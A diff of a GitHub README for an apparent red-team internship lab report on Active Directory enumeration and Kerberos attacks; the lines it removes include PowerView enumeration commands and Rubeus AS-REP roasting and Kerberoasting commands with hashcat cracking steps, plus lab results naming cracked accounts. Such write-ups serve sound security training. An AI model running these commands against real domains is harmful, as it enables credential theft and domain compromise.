@@ -1,106 +1,66 @@
-<div align="center">
+<p align="center"><img src="https://capsule-render.vercel.app/api?type=waving&color=0:0f2027,50:203a43,100:2c5364&height=170&section=header&text=WEEK%2007%20ACTIVE%20DIRECTORY&fontSize=36&fontColor=00ff9d&animation=fadeIn&fontAlignY=38&desc=AD%20Enumeration%20and%20Kerberos%20Attacks&descAlignY=58&descColor=ffffff" alt="WEEK 07 ACTIVE DIRECTORY"></p>
 
-<img src="https://img.shields.io/badge/Cyberster-Red%20Team%20Internship-red?style=for-the-badge&logo=shield&logoColor=white"/>
-<img src="https://img.shields.io/badge/Week-07-darkred?style=for-the-badge"/>
-<img src="https://img.shields.io/badge/Track-Offensive%20Security-black?style=for-the-badge"/>
+<p align="center"><img src="https://readme-typing-svg.demolab.com?font=Fira+Code&size=18&duration=2600&pause=900&color=00FF9D&center=true&vCenter=true&width=640&lines=Learn.+Build.+Prove+it.;Findings+need+evidence+and+a+fix.;The+scanner+proposes.+The+evidence+disposes." alt="Typing SVG"></p>
 
-# 🛡️ Week 07 — Active Directory Enumeration & Kerberos Attacks
-### Cyberster Red Team Internship
+```mermaid
+flowchart LR
+  A["🎯 Target"] --> B["🛡️ Work"] --> C["📊 Evidence"] --> D["📄 Report + fix"]
+```
 
-**Juraij Sadaqat | Roll No: CSI-B1-617**
-
-</div>
-
----
-
-## 📋 Overview
-
-This repository contains the **Week 07 Technical Lab Report** from my Red Team Internship at **Cyberster**. This week focused on Active Directory architecture, enumeration techniques, and Kerberos-based credential attacks — all performed in an isolated, authorized lab environment.
-
----
-
-## 📄 Full Report
-
-| Document | Link |
+| 🏷️ | 🏷️ |
 |---|---|
-| 📘 Week 07 Full Report (DOCX) | [📥 Click Here to View Report](https://github.com/juraijmughal378-png/Cyberster-Red-Team-Internship-Week-07-Active-Directory-Enumeration-Kerberos-Attacks/blob/main/Week07_AD_Kerberos_Report.docx) |
+| <img alt="Docs" src="https://img.shields.io/badge/Docs-3776AB?style=for-the-badge&logoColor=white"> | <a href="https://github.com/juraijmughal378-png/Cyberster-Red-Team-Internship-Week-07-Active-Directory-Enumeration-Kerberos-Attacks/stargazers"><img alt="GitHub stars" src="https://img.shields.io/github/stars/juraijmughal378-png/Cyberster-Red-Team-Internship-Week-07-Active-Directory-Enumeration-Kerberos-Attacks?style=for-the-badge&color=yellow&logo=github&logoColor=black"></a> |
+| <img alt="Authorised only" src="https://img.shields.io/badge/Authorised%20targets-ONLY-critical?style=for-the-badge&logo=shield&logoColor=white"> | <img alt="Status" src="https://img.shields.io/badge/Status-Documented-brightgreen?style=for-the-badge"> |
 
----
+<p align="center"><a href="https://github.com/juraijmughal378-png/Cyberster-Red-Team-Internship-Week-07-Active-Directory-Enumeration-Kerberos-Attacks"><img height="150" src="https://github-readme-stats.vercel.app/api/pin/?username=juraijmughal378-png&repo=Cyberster-Red-Team-Internship-Week-07-Active-Directory-Enumeration-Kerberos-Attacks&theme=tokyonight&hide_border=true" alt="Repo stats"></a> <img height="150" src="https://github-readme-stats.vercel.app/api/top-langs/?username=juraijmughal378-png&layout=compact&theme=tokyonight&hide_border=true" alt="Top languages"></p>
 
-## 🎯 Tasks Covered
+> [!IMPORTANT]
+> 🚦 **About:** 🛡️ Week 07 — Active Directory Enumeration & Kerberos Attacks
 
-### ✅ Task 01 — Active Directory Architecture
-Understanding the core building blocks of enterprise AD environments:
-- Domain Controllers — NTDS.dit, Kerberos (port 88), NTLM fallback
-- Global Catalog — Forest-wide object search (port 3268)
-- Organizational Units — Delegation, GPO linking, nested hierarchy
-- Group Policy Objects — LSDOU processing order, attacker persistence mechanism
-- Protocol Breakdown — LDAP (389/636), SMB (445), RPC (135+dynamic)
-- Forest & Tree Architecture — The ultimate Red Team target
+## 🤔 Why
 
----
+🛡️ Week 07 — Active Directory Enumeration & Kerberos Attacks
 
-### ✅ Task 02 — Active Directory Enumeration
+**🐉 The scanner proposes. The evidence disposes.**
 
-Mapping the entire domain silently using only legitimate authenticated queries:
+## ✨ Highlights
 
-| Tool | Purpose | Result |
-|---|---|---|
-| **PowerView** | Enumerate users, groups, computers | Full domain map |
-| **Invoke-UserHunter** | Find active Domain Admin sessions | Admin session on Salsa.acme.local identified |
-| **SharpHound** | Collect all AD objects | 85,162 objects in under 6 minutes |
-| **BloodHound** | Visualize attack paths | Shortest path to Domain Admin found |
-| **LDAPPER** | Direct LDAP SPN queries | SQLAdminSAN account with MSSQLSvc SPNs discovered |
+| | |
+|---|---|
+| 🛡️ | **Domain Controllers — NTDS.dit, Kerberos (port 88), NTLM fallback** |
+| 🔎 | **Global Catalog — Forest-wide object search (port 3268)** |
+| ⚙️ | **Organizational Units — Delegation, GPO linking, nested hierarchy** |
+| 📊 | **Group Policy Objects — LSDOU processing order, attacker persistence mechanism** |
+| 🧪 | **Protocol Breakdown — LDAP (389/636), SMB (445), RPC (135+dynamic)** |
+| 🔐 | **Forest & Tree Architecture — The ultimate Red Team target** |
 
-**Key PowerView Commands Used:**
-```powershell
-Import-Module .\PowerView.ps1
-Get-NetUser | Select-Object samaccountname, description, pwdlastset
-Get-NetComputer | Select-Object name, operatingsystem, dnshostname
-Get-NetGroup -GroupName 'Domain Admins' | Get-NetGroupMember
-Get-NetUser -UACFilter DONT_REQ_PREAUTH
-Invoke-UserHunter
+## 🚀 Quickstart
+
+```bash
+git clone https://github.com/juraijmughal378-png/Cyberster-Red-Team-Internship-Week-07-Active-Directory-Enumeration-Kerberos-Attacks.git
 ```
 
----
+<details><summary>📄 Full report & links</summary>
 
-### ✅ Task 03 — AS-REP Roasting
+- 🔗 [Repository](https://github.com/juraijmughal378-png/Cyberster-Red-Team-Internship-Week-07-Active-Directory-Enumeration-Kerberos-Attacks)
 
-Exploiting accounts with Kerberos pre-authentication disabled — no credentials required to begin:
+</details>
 
-```powershell
-# Step 1: Identify vulnerable accounts
-Get-NetUser -UACFilter DONT_REQ_PREAUTH
+## 🧭 Guardrails
 
-# Step 2: Request AS-REP hash using Rubeus
-.\Rubeus.exe asreproast /format:hashcat /outfile:asrep_hashes.txt
+> [!WARNING]
+> Lab / authorised targets only — written permission before testing anything you do not own.
 
-# Step 3: Crack offline with Hashcat (Mode 18200)
-hashcat -m 18200 asrep_hashes.txt /usr/share/wordlists/rockyou.txt
-```
+- ✅ **Authorised targets only**
+- 🪪 **Honest evidence** — results labelled as observed, nothing inflated
+- 📄 **Fix included** — findings carry remediation, not just problems
 
-**Result:** Accounts john.smith and svcadcs compromised — hashes cracked in under 20 seconds on GPU hardware.
+## 👥 Contributors
 
----
+<p align="center"><a href="https://github.com/juraijmughal378-png"><img src="https://github.com/juraijmughal378-png.png?size=80" width="70" alt="Juraij Sadaqat"></a></p>
 
-### ✅ Task 04 — Kerberoasting
+<p align="center">🐉 <b><a href="https://github.com/juraijmughal378-png">Juraij Sadaqat</a></b> — author, Web Application Penetration Tester | CEH · <a href="https://juraijmughal378-png.github.io/juraij-cyber-portfolio/">Portfolio</a></p>
 
-Requesting TGS tickets for SPN-registered service accounts and cracking them completely offline:
+<p align="center"><img src="https://github-readme-activity-graph.vercel.app/graph?username=juraijmughal378-png&theme=tokyo-night&hide_border=true&area=true" alt="Contribution activity"></p>
 
-```powershell
-# Step 1: Enumerate SPN accounts via LDAP
-Get-NetUser -SPN | Select-Object samaccountname, serviceprincipalname
-
-# Step 2: Request TGS tickets
-.\Rubeus.exe kerberoast /format:hashcat /outfile:tgs_hashes.txt
-
-# Step 3: Crack offline with Hashcat (Mode 13100)
-hashcat -m 13100 tgs_hashes.txt /usr/share/wordlists/rockyou.txt
-hashcat -m 13100 tgs_hashes.txt /usr/share/wordlists/rockyou.txt -r best64.rule
-```
-
-**Result:** SQLAdminSAN service account cracked — access to multiple MSSQLSvc instances across the domain. Zero additional network traffic generated after the initial TGS request.
-
----
-
-## ⚔️ Complete Attack Chain
+<p align="center"><img src="https://capsule-render.vercel.app/api?type=waving&color=0:2c5364,50:203a43,100:0f2027&height=90&section=footer" alt="footer"></p>
